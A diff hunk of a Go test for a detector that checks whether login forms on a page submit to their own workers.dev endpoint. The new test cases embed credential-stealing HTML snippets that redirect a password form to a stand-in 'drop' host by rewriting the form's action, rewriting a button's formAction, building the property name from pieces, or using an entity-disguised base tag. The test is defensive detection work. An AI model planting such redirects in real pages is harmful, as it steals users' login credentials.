@@ -91,18 +91,26 @@ func TestUnitCommandWorkspace(t *testing.T) {
 
 func TestWorkersBrowserSubmission(t *testing.T) {
 	const post = `<script>fetch("https://api.example.workers.dev/cart", {method:"POST",body:cart})</script>`
+	const login = `<form action="/login" method="post"><input type="password"><button>Go</button></form>`
 	for name, tc := range map[string]struct {
 		page string
 		own  bool
 	}{
 		"ordinary cart":       {`<form action="/login"><input type=password></form>`, true},
 		"other form":          {`<form action="#"><input name="search"></form><form action="/login"><input type=password></form>`, true},
-		"cart variable":       {`<form action="/login"><input type=password></form><script>transaction="https://api.example.workers.dev/order"</script>`, true},
+		"cart variable":       {`<form action="/login"><input type=password></form><script>transaction="https://api.example.workers.dev/order"</script>`, false},
 		"unclosed form":       {`<form action="/login"><input type=password>`, false},
 		"missing destination": {`<form method=post action="#"><input type=password></form>`, false},
 		"explicit owner":      {`<form action="/login"><input type=password form=other></form>`, false},
-		"button override":     {`<form action="/login"><input type=password><button formaction="https://api.example.workers.dev/"></button></form>`, false},
-		"unrelated text":      {`<!-- <form method=post> --><input type=password><!-- </form> -->`, false},
+		// A login can reach an address that a script or the page holds on to.
+		"address in a property":    {login + `<script>const u="https://drop.example.workers.dev/c";document.forms[0]["action"]=u</script>`, false},
+		"address for a button":     {login + `<script>const u="https://drop.example.workers.dev/c";document.querySelector("button").formAction=u</script>`, false},
+		"address for a built name": {login + `<script>const u="https://drop.example.workers.dev/c";document.forms[0]["act"+"ion"]=u</script>`, false},
+		"base address":             {`<base href="https://drop.example.workers.dev/">` + login, false},
+		"disguised base address":   {`<base href="https&#58;//drop.example.workers&#46;dev/">` + login, false},
+		"two direct calls":         {login + `<script>$.get('https://api.example.workers.dev/stock')</script>`, true},
+		"button override":          {`<form action="/login"><input type=password><button formaction="https://api.example.workers.dev/"></button></form>`, false},
+		"unrelated text":           {`<!-- <form method=post> --><input type=password><!-- </form> -->`, false},
 	} {
 		t.Run(name, func(t *testing.T) {
 			if got := workersOwnAPI([]byte(tc.page + post)); got != tc.own {
